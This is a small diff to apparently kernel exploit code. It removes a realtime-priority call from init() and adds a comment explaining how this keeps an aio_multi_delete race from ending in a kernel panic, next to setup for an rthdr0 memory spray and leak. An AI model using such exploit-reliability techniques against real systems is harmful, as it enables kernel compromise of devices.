@@ -440,7 +440,15 @@ function init() {
   logger.info('Environment init started...');
 
   pin_to_core(MAIN_CORE);
-  set_rtprio(RTP);
+
+  // Intentionally do NOT raise the main thread to realtime priority. The race
+  // worker is pinned to the same core at RTP; if main were equal priority it
+  // could preempt the worker *inside* aio_multi_delete() after the entry slot
+  // has been NULLed but before the syscall writes race_out[1]. race_out[1]
+  // would still read 0xffffffff, so the poll guard would pass and
+  // aio_multi_poll() would NULL-deref -> kernel panic at 'mark poll-pre'.
+  // With main at default priority the RT worker always runs to completion or
+  // blocks in soclose() before main is scheduled again, so the poll is safe.
 
   // Prepare spray/leak rthdr0
   spray_rthdr0_addr = mem.alloc(0x100);
